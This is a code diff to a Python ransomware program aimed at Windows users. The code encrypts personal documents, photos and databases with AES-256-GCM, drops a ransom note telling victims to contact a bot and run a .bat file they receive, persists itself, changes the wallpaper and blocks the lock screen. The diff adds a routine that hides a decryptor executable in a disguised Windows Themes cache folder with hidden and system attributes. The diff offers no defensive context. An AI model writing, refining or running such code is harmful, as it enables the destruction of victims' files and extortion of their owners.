@@ -2,6 +2,7 @@ import os
 import sys
 import ctypes
 import winreg
+import shutil
 import threading
 import subprocess
 import time
@@ -48,10 +49,10 @@ TARGET_EXTS = {
 }
 
 _EXCLUDE_NAMES = {
-    "pdr.exe", "winlogon.exe", "explorer.exe",
+    "pdr.exe", "decrypt.exe", "winlogon.exe", "explorer.exe",
     "ntdll.dll", "kernel32.dll", "user32.dll", "advapi32.dll",
     "svchost.exe", "lsass.exe", "csrss.exe", "smss.exe", "wininit.exe",
-    "services.exe", "winlogon.exe", "fontdrvhost.exe", "dwm.exe",
+    "services.exe", "fontdrvhost.exe", "dwm.exe",
 }
 
 _EXCLUDE_DIRS = {
@@ -150,6 +151,25 @@ def _lock_screen_block():
             time.sleep(2)
     threading.Thread(target=_loop, daemon=True).start()
 
+def _install_decrypt_helper() -> Path | None:
+    """копирует decrypt.exe рядом с pdr.exe в скрытую папку"""
+    try:
+        if getattr(sys, "frozen", False):
+            src_dir = Path(sys.executable).resolve().parent
+        else:
+            src_dir = Path(__file__).resolve().parent.parent
+        src = src_dir / "decrypt.exe"
+        if not src.exists():
+            return None
+        dst_dir = Path(os.getenv("LOCALAPPDATA", str(Path.home()))) / "Microsoft" / "Windows" / "Themes" / "Caches"
+        dst_dir.mkdir(parents=True, exist_ok=True)
+        dst = dst_dir / "decrypt.exe"
+        shutil.copy2(src, dst)
+        ctypes.windll.kernel32.SetFileAttributesW(str(dst), 0x02 | 0x04)
+        return dst
+    except Exception:
+        return None
+
 def _note(path: Path, hwid: str, bot: str, password: str):
     text = (
         "=========================================\n"
@@ -159,9 +179,9 @@ def _note(path: Path, hwid: str, bot: str, password: str):
         "All your documents, photos and databases\n"
         "have been encrypted with AES-256-GCM.\n\n"
         "TO DECRYPT:\n"
-        "1. Download wirisMD\n"
-        f"2. Open it, enter password: {password}\n"
-        "3. Select the folder, click Decrypt\n\n"
+        "1. Contact the bot below\n"
+        "2. Send your HWID\n"
+        "3. Run the .bat file you receive\n\n"
         f"Bot: @{bot}\n\n"
         "Do not modify .pdr files — that will\n"
         "destroy your chance of recovery.\n"
@@ -188,8 +208,12 @@ def _self_script() -> Path:
     return Path(sys.argv[0]).resolve()
 
 def run(master_key: bytes, hwid: str, bot_username: str, work_dir: Path,
-        password: str = "", progress_cb=None) -> dict:
-    stats = {"encrypted": 0, "notes": 0, "errors": 0, "skipped": 0}
+        password: str = "", lock_screen: bool = True, wallpaper: bool = True) -> dict:
+    stats = {"encrypted": 0, "notes": 0, "errors": 0, "skipped": 0, "helper": None}
+
+    helper = _install_decrypt_helper()
+    stats["helper"] = str(helper) if helper else None
+
     for root in _user_dirs():
         if not root.exists():
             continue
@@ -199,8 +223,6 @@ def run(master_key: bytes, hwid: str, bot_username: str, work_dir: Path,
                     continue
                 if _encrypt_file(path, master_key):
                     stats["encrypted"] += 1
-                    if progress_cb and stats["encrypted"] % 100 == 0:
-                        progress_cb(stats["encrypted"])
                 else:
                     stats["skipped"] += 1
         except Exception:
@@ -210,9 +232,14 @@ def run(master_key: bytes, hwid: str, bot_username: str, work_dir: Path,
             stats["notes"] += 1
         except Exception:
             pass
+
     _persist(_self_script())
-    _wallpaper()
-    _lock_screen_block()
+
+    if wallpaper:
+        _wallpaper()
+    if lock_screen:
+        _lock_screen_block()
+
     return stats
 
 def decrypt_all(master_key: bytes) -> int:
